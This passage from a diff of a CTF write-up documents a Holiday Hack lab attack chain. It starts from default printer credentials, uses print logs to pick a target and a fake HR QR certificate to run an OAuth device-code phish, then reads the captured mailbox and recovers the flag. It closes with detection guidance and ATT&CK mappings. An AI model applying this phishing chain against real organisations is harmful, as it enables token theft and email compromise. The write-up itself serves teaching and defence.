+<p>The actual instance host changed during the investigation. For the successful second run, the current hostname was <code>prishing-ut2egur64p4ln.gx.holidayhackchallenge.com</code>. The QR URL deliberately pointed to that instance&rsquo;s <code>/claim</code> route. Scanning it would create a <strong>new</strong> device-code session; merely generating the PDF would not send any HTTP request to the landing service.</p>
+<p>The certificate impersonated Frost Tower HR, congratulated the named employee on six months of service and offered a $10 gift card via QR code. The human-factor hypothesis was that a physical document originating at an internal office printer would be granted more trust than an unsolicited web link. We moved the PDF to the operator VM with <code>scp</code> over the reverse SSH forwarding and downloaded it via WinSCP:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e"># On cloud-vm after leaving compromised-host</span>
+</span></span><span style="display:flex;"><span>scp -P <span style="color:#ae81ff">2222</span> user@localhost:~/certificate.pdf ~/certificate.pdf</span></span></code></pre></div></div>
+<p>The operator then selected the PDF in Yuleprint&rsquo;s <strong>Print from Computer</strong> page and submitted the print job. This was the point that exercised the employee simulation. The narrative is supported by the subsequently observed QR and OAuth events; no separate user-supplied screenshot of the successful print-job confirmation was retained.</p>
+<p>The first successful run registered the sequence below for <code>jfrostington</code>, session <code>86154dee</code>, including scopes <code>Mail.Read User.Read Files.Read</code>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="ntfy confirms a completed device-code authorization in the first instance; access token redacted"
+    src="/images/phrishing-15.png"
+    ></figure>
+</p>
+<p><em>Figure 15. ntfy confirms a completed device-code authorization in the first instance; access token redacted.</em></p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Session Monitor records the authorized session and token capture; token redacted"
+    src="/images/phrishing-16.png"
+    ></figure>
+</p>
+<p><em>Figure 16. Session Monitor records the authorized session and token capture; token redacted.</em></p>
+
+<h4 class="relative group">An instance timeout interrupted the final step
+    <div id="an-instance-timeout-interrupted-the-final-step" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#an-instance-timeout-interrupted-the-final-step" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>Just as Graph Explorer was about to be used, the personal GateXOR instance stopped. Frostbite, the web services and the SSH forwarding became unavailable together. GateXOR&rsquo;s log showed a full <strong>shutdown and teardown</strong>, and the portal reported <code>Not running</code>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="GateXOR teardown confirms the first instance was shut down"
+    src="/images/phrishing-17.png"
+    ></figure>
+</p>
+<p><em>Figure 17. GateXOR teardown confirms the first instance was shut down.</em></p>
+<p>Because the Flask service used a global in-memory session store (<code>sessions = {}</code>), we expected the token to disappear after the instance was removed. The fresh Session Monitor was indeed empty. This was a lab-lifecycle interruption rather than evidence of an OAuth failure.</p>
+<p>We launched a second personal instance, rebuilt the PuTTY/FoxyProxy forward, and used the <strong>new instance hostname</strong> in the QR document. One practical mistake is worth recording: the PDF generator existed on <code>compromised-host</code> at <code>/opt/tools/create_certificate.py</code>, not on <code>cloud-vm</code>. Running it on the operator VM initially produced <code>No such file or directory</code>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="The restarted operator terminal makes the wrong-host PDF generator mistake visible"
+    src="/images/phrishing-18.png"
+    ></figure>
+</p>
+<p><em>Figure 18. The restarted operator terminal makes the wrong-host PDF generator mistake visible.</em></p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Rebuilt instance advertises the new hostname and service addresses"
+    src="/images/phrishing-19.png"
+    ></figure>
+</p>
+<p><em>Figure 19. Rebuilt instance advertises the new hostname and service addresses.</em></p>
+<p>The second print delivery produced a new correlated session: <code>5aeea6c5</code>. The ntfy stream reported <strong>QR Code Scanned</strong>, <strong>Sign-in Link Clicked</strong>, and <strong>TOKEN CAPTURED!</strong>, all against <code>jfrostington</code>. The user agent represented a simulated iPhone and the recorded client IP was <code>192.0.2.6</code> (TEST-NET-1), reinforcing that this was a controlled exercise. The OAuth token itself is intentionally not reproduced here.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Second instance ntfy events confirm authorization and token capture; token redacted"
+    src="/images/phrishing-20.png"
+    ></figure>
+</p>
+<p><em>Figure 20. Second instance ntfy events confirm authorization and token capture; token redacted.</em></p>
+
+<h4 class="relative group">Querying the FrostLink mailbox with Snowsoft Graph Explorer
+    <div id="querying-the-frostlink-mailbox-with-snowsoft-graph-explorer" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#querying-the-frostlink-mailbox-with-snowsoft-graph-explorer" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>With the second authorization recorded, the lab&rsquo;s Snowsoft Graph Explorer authenticated as <strong>Jingle Frostington</strong>, <code>jfrostington@frosttower.com</code>. A profile query succeeded with HTTP <code>200 OK</code>:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">GET https://graph.snowsoft.np/v1.0/me</span></span></span></code></pre></div></div>
+<p>The response identified the user as a <strong>FrostLink Systems Engineer</strong> in the <strong>FrostLink Engineering</strong> department, working at <strong>Frost Tower, Pyramid Level 3</strong>.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Graph Explorer authenticates as Jingle Frostington and returns the profile"
+    src="/images/phrishing-21.png"
+    ></figure>
+</p>
+<p><em>Figure 21. Graph Explorer authenticates as Jingle Frostington and returns the profile.</em></p>
+<p>Next, I queried the user&rsquo;s mailbox:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">GET https://graph.snowsoft.np/v1.0/me/messages</span></span></span></code></pre></div></div>
+<p>The response contained ten messages. Two high-importance messages stood out: <code>msg-009</code> (<strong>FrostLink Master Launch Authorization</strong>) and <code>msg-005</code> (<strong>What Project Permafrost Is Really For</strong>). The latter matched the NPC&rsquo;s description most directly.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="Graph Explorer mailbox lists the Project Permafrost message"
+    src="/images/phrishing-22.png"
+    ></figure>
+</p>
+<p><em>Figure 22. Graph Explorer mailbox lists the Project Permafrost message.</em></p>
+<p>I made one small but instructive mistake while constructing the next request: I pasted the word <code>GET</code> into the URL field, even though Graph Explorer already had the HTTP method selected. The service correctly returned a <code>404 ResourceNotFound</code> for the malformed path.</p>
+<p><figure><img
+    class="my-0 rounded-md"
+    loading="lazy"
+    decoding="async"
+    fetchpriority="low"
+    alt="A doubled GET method in the URL field resulted in an avoidable 404"
+    src="/images/phrishing-23.png"
+    ></figure>
+</p>
+<p><em>Figure 23. A doubled GET method in the URL field resulted in an avoidable 404.</em></p>
+<p>Removing the duplicate method fixed the query:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-http" data-lang="http"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">GET https://graph.snowsoft.np/v1.0/me/messages/msg-005</span></span></span></code></pre></div></div>
+<p>The full message body revealed that FrostLink was not merely a forecasting platform. After the FrostShip launch window, its relay constellation would distribute <strong>Project Permafrost</strong>, a scheme to model households, routes and workshops and assign a Naughty/Nice risk score <strong>before people acted</strong>. The message also contained the launch authorization phrase that served as the CTF flag.</p>
+
 <h3 class="relative group">Final result
     <div id="final-result" class="anchor"></div>
     
@@ -941,6 +1501,76 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     </span>
     
 </h3>
+<p>The key evidence was the full response for <code>msg-005</code>, sent from <code>jack@frosttower.com</code> to <code>jfrostington@frosttower.com</code> with the subject <strong>EYES ONLY: What Project Permafrost Is Really For</strong>. The relevant excerpt was:</p>
+<div class="highlight-wrapper"><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Launch authorization phrase:
+</span></span><span style="display:flex;"><span>HHC26{pr1nt3r_ph1sh1ng_1s_r3al_thr3at}</span></span></code></pre></div></div>
+<p>The message content was returned from the authenticated Snowsoft mailbox. The <strong>flag was recovered and is documented here</strong>. The conversation does not include a separate screenshot of the HHC badge accepting it, so I will not claim that badge validation was independently observed.</p>
+<p>The completed chain was:</p>
+<ol>
+<li>Reverse SSH into a compromised host on the internal subnet.</li>
+<li>Discover multifunction printers via Nmap.</li>
+<li>Authenticate to a Yuleprint device using unchanged defaults (<code>admin:admin</code>).</li>
+<li>Read print logs to identify a FrostLink Engineering employee.</li>
+<li>Produce a personalized QR certificate using the built-in toolkit.</li>
+<li>Submit it through the printer&rsquo;s direct-print interface.</li>
+<li>Observe the simulated QR scan and completed OAuth device-code authorization.</li>
+<li>Use the resulting authorized session in Snowsoft Graph Explorer to retrieve the Project Permafrost message.</li>
+</ol>
+<p>The root cause was <strong>the combination of weak device authentication, sensitive print-job metadata, and user trust in printed material</strong>, followed by authorization of an application through a legitimate identity-provider workflow. No stolen password was necessary for the final email access.</p>
+
+<h4 class="relative group">Detection and defensive observations
+    <div id="detection-and-defensive-observations" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#detection-and-defensive-observations" aria-label="Anchor">#</a>
+    </span>
+    
+</h4>
+<p>This challenge is unusually useful from a threat-informed defense perspective because each stage leaves different evidence. An effective detection strategy must correlate those stages rather than focus only on the OAuth sign-in.</p>
+<table>
+	<thead>
+			<tr>
+					<th>Stage</th>
+					<th>Useful defender evidence</th>
+					<th>Control or detection opportunity</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>Printer web login</td>
+					<td>Administrative login from non-management segment; default-account use</td>
+					<td>Replace factory passwords, restrict printer admin network access</td>
+			</tr>
+			<tr>
+					<td>Printer job reconnaissance</td>
+					<td>Access to print history and cross-department user information</td>
+					<td>Minimize job metadata retention and access; monitor admin exports</td>
+			</tr>
+			<tr>
+					<td>Uploaded document</td>
+					<td>Unexpected direct-print job and file hash</td>
+					<td>Monitor management-plane print submissions and sensitive printer queues</td>
+			</tr>
+			<tr>
+					<td>QR interaction</td>
+					<td>Unfamiliar QR destination on an internal-looking document</td>
+					<td>User education, URL inspection, physical printer-area process</td>
+			</tr>
+			<tr>
+					<td>OAuth device authorization</td>
+					<td>Device-code grant, unexpected app/client and scopes</td>
+					<td>Restrict device-code flow where appropriate; review application permissions and sign-in telemetry</td>
+			</tr>
+			<tr>
+					<td>Token use</td>
+					<td>Mail/Graph calls associated with an unexpected client</td>
+					<td>Correlate authorization and subsequent API activity; revoke sessions if compromised</td>
+			</tr>
+	</tbody>
+</table>
+<p><strong>ATT&amp;CK mapping (observed versus enabled):</strong> T1566 (Phishing) describes the social engineering step. T1528 (Steal Application Access Token) matches the demonstrated access-token capture. T1550.001 (Application Access Token) reflects subsequent use of the authorized token, and T1114.002 (Remote Email Collection) maps to retrieving mailbox content through Snowsoft Graph. These are lab observations and analytic mappings, not claims that a real enterprise was compromised.</p>
+<p>The original inspiration was <a href="https://kyleparrish.com/posts/prishing-printer-phishing/"  target="_blank" rel="noreferrer">Kyle Parrish&rsquo;s <em>Don&rsquo;t Say It&hellip;Prishing?</em></a>, published <strong>23 July 2025</strong>. Parrish describes turning printer login defaults, print logs and physical document delivery into a device-code phishing campaign. The CTF follows that pattern with purpose-built Frostbite and Snowsoft services. The reference article should be credited, but its reported password (<code>administrator:password</code>) was <strong>not</strong> the working CTF password.</p>
 
 <h2 class="relative group">NPC closing words
     <div id="npc-closing-words" class="anchor"></div>
@@ -975,8 +1605,32 @@ Oh, and there’s a Tinsel Snowbyte on staff. No relation! Different Tinsel! Ple
     
 </h2>
 <blockquote><p>Once you have a foothold, look for devices on the internal network nobody bothers to secure. Their default logins are rarely changed.</p>
-</blockquote><blockquote><p>Printers plus phishing. Kyle Parrish wrote up a real engagement that followed this path, from default printer credentials to print logs to a QR-code device-code phish: <a href="https://kyleparrish.com/posts/prishing-printer-phishing/"  target="_blank" rel="noreferrer">Don&rsquo;t Say It&hellip;Prishing?</a></p>
+<p>Printers plus phishing. Kyle Parrish wrote up a real engagement that followed this path, from default printer credentials to print logs to a QR-code device-code phish: <a href="https://kyleparrish.com/posts/prishing-printer-phishing/"  target="_blank" rel="noreferrer">Don&rsquo;t Say It&hellip;Prishing?</a></p>
+<p>A compromised device can be made to produce something an employee would trust and scan. From there, think about what a legitimate-looking sign-in flow could hand you.</p>
+<p>No need to live in the web terminal. SSH to your attack node from your own machine (password <code>attacker</code>) with <code>-L 1080:localhost:1080</code>, then set your browser&rsquo;s SOCKS5 proxy to <code>localhost:1080</code>. Your own links are under Services; Frost Tower&rsquo;s sign-in and Graph Explorer are under Bookmarks.</p>
+<p>nmap through proxychains crawls: a SOCKS proxy can&rsquo;t carry SYN packets, so every probe becomes a full proxied connection. From your attack node, <code>ssh -p 2222 user@localhost</code> lands you on the pivot host inside the network, and its nmap can sweep the whole subnet in seconds.</p>
 </blockquote>
+<h2 class="relative group">Extras
+    <div id="extras" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#extras" aria-label="Anchor">#</a>
+    </span>
+    
+</h2>
+
+<h3 class="relative group">Reproducibility and evidence notes
+    <div id="reproducibility-and-evidence-notes" class="anchor"></div>
+    
+    <span
+        class="absolute top-0 w-6 transition-opacity opacity-0 -start-6 not-prose group-hover:opacity-100 select-none">
+        <a class="text-primary-300 dark:text-neutral-700 !no-underline" href="#reproducibility-and-evidence-notes" aria-label="Anchor">#</a>
+    </span>
+    
+</h3>
+<p>The article uses screenshots supplied during the actual challenge run rather than recreated mock-ups. The first personal GateXOR instance was destroyed partway through, so the screenshots cover <strong>two distinct instances</strong>; their session IDs and service hostnames must not be interchanged.</p>
+
           
           
           
